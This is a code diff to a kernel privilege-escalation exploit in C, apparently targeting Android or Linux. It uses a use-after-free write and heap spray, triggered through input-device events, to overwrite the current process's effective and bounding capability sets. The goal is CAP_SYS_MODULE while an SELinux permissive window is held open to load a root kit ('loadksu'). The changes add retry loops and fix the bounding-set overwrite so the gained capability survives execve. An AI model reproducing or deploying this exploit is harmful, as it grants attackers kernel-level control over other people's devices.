@@ -97,7 +97,7 @@ static int g_no_avc;
 static int g_avc_only;
 static int g_avc_test;
 static int g_store_count;
-static int g_pre_reports = 1;
+static int g_pre_reports = 0; /* no real-device pre-reports: each one emits SW_MUTE_DEVICE=1 (mic mute) */
 static int g_switch_state_set;
 static int g_prepatched;
 static uint64_t g_avc_off = 0x0c;
@@ -483,6 +483,10 @@ static int direct_uaf_write_n(uint64_t target, int syn_zero, int reports) {
     unsigned char *payload = malloc(SPRAY_LEN);
     int rc = -1;
 
+    if (syn_zero == 0 && reports != 1) {
+        P("[!] value mode: reports %d -> 1 (avoid extra input_value slots)\n", reports);
+        reports = 1;
+    }
     if (g_spray_fake > SPRAY_MAX) g_spray_fake = SPRAY_MAX;
     for (int i = 0; i < g_spray_fake; i++) fake[i] = -1;
     if (!payload) return -1;
@@ -1083,16 +1087,29 @@ int main(int argc, char **argv) {
     if (avc_ok) {
         if (!g_no_caps && !g_avc_test) {
             g_switch_state = 0;
-            g_pre_reports = 1; /* pre-toggle so two pad reports produce a
-                                * single stored slot at 0x3e; without it the
-                                * second slot lands on cap_bset. */
-            (void)direct_uaf_write_n(live + CRED_CAP_EFF - 2, 0, 2);
+            g_pre_reports = 0; /* single post-destroy report stores
+                                * {EV_SW,14,1} at 0x3e; no real-touch event. */
             uint64_t caps[2] = { 0, 0 };
-            if (cmd_caps(go, st, caps) == 0) {
-                caps_ok = (caps[0] & (1ULL << 16)) != 0;
-                P("[*] caps eff=%#llx bnd=%#llx\n",
-                  (unsigned long long)caps[0], (unsigned long long)caps[1]);
+            int eff_ok = 0, bnd_ok = 0;
+            for (int t = 0; t < 3 && !eff_ok; t++) {
+                (void)direct_uaf_write_n(live + CRED_CAP_EFF - 2, 0, 1);
+                if (cmd_caps(go, st, caps) == 0) {
+                    eff_ok = (caps[0] & (1ULL << 16)) != 0;
+                    P("[*] caps eff=%#llx bnd=%#llx\n",
+                      (unsigned long long)caps[0], (unsigned long long)caps[1]);
+                }
             }
+            /* bset must carry CAP_SYS_MODULE too, otherwise execve()
+             * recomputes effective from bset and drops it. */
+            for (int t = 0; t < 3 && !bnd_ok; t++) {
+                (void)direct_uaf_write_n(live + CRED_CAP_BSET - 2, 0, 1);
+                if (cmd_caps(go, st, caps) == 0) {
+                    bnd_ok = (caps[1] & (1ULL << 16)) != 0;
+                    P("[*] caps2 eff=%#llx bnd=%#llx\n",
+                      (unsigned long long)caps[0], (unsigned long long)caps[1]);
+                }
+            }
+            caps_ok = eff_ok && bnd_ok;
         }
         P("[+] avc: permissive window open; releasing loadksu\n");
         (void)write(go, "L", 1);
@@ -1113,14 +1130,26 @@ int main(int argc, char **argv) {
 
     if (!g_no_caps && !g_avc_test) {
         g_switch_state = 0;
-        g_pre_reports = 1;
-        (void)direct_uaf_write_n(live + CRED_CAP_EFF - 2, 0, 2);
+        g_pre_reports = 0;
         uint64_t caps[2] = { 0, 0 };
-        if (cmd_caps(go, st, caps) == 0) {
-            caps_ok = (caps[0] & (1ULL << 16)) != 0;
-            P("[*] caps eff=%#llx bnd=%#llx\n",
-              (unsigned long long)caps[0], (unsigned long long)caps[1]);
+        int eff_ok = 0, bnd_ok = 0;
+        for (int t = 0; t < 3 && !eff_ok; t++) {
+            (void)direct_uaf_write_n(live + CRED_CAP_EFF - 2, 0, 1);
+            if (cmd_caps(go, st, caps) == 0) {
+                eff_ok = (caps[0] & (1ULL << 16)) != 0;
+                P("[*] caps eff=%#llx bnd=%#llx\n",
+                  (unsigned long long)caps[0], (unsigned long long)caps[1]);
+            }
         }
+        for (int t = 0; t < 3 && !bnd_ok; t++) {
+            (void)direct_uaf_write_n(live + CRED_CAP_BSET - 2, 0, 1);
+            if (cmd_caps(go, st, caps) == 0) {
+                bnd_ok = (caps[1] & (1ULL << 16)) != 0;
+                P("[*] caps2 eff=%#llx bnd=%#llx\n",
+                  (unsigned long long)caps[0], (unsigned long long)caps[1]);
+            }
+        }
+        caps_ok = eff_ok && bnd_ok;
     }
 
     uint32_t ug[2] = { 0xffffffffu, 0xffffffffu };
